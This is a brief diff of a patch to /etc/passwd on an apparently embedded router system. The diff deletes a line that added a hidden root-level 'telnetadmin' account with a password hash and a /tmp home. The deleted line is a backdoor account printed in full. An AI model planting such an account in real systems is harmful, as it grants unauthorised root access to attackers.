@@ -1,8 +1,7 @@
 --- a/etc/passwd
 +++ b/etc/passwd
-@@ -7,3 +7,5 @@
+@@ -7,3 +7,4 @@
  dnsmasq:x:453:453:dnsmasq:/var/run/dnsmasq:/bin/false
  logd:x:514:514:logd:/var/run/logd:/bin/false
  ubus:x:81:81:ubus:/var/run/ubus:/bin/false
 +ctuser:x:1000:1000:ct_user:/tmp/:/bin/ash
-+telnetadmin:$1$fh040$IhPVLkIMrqBZPOQMgtxU70:0:0:root:/tmp:/bin/sh
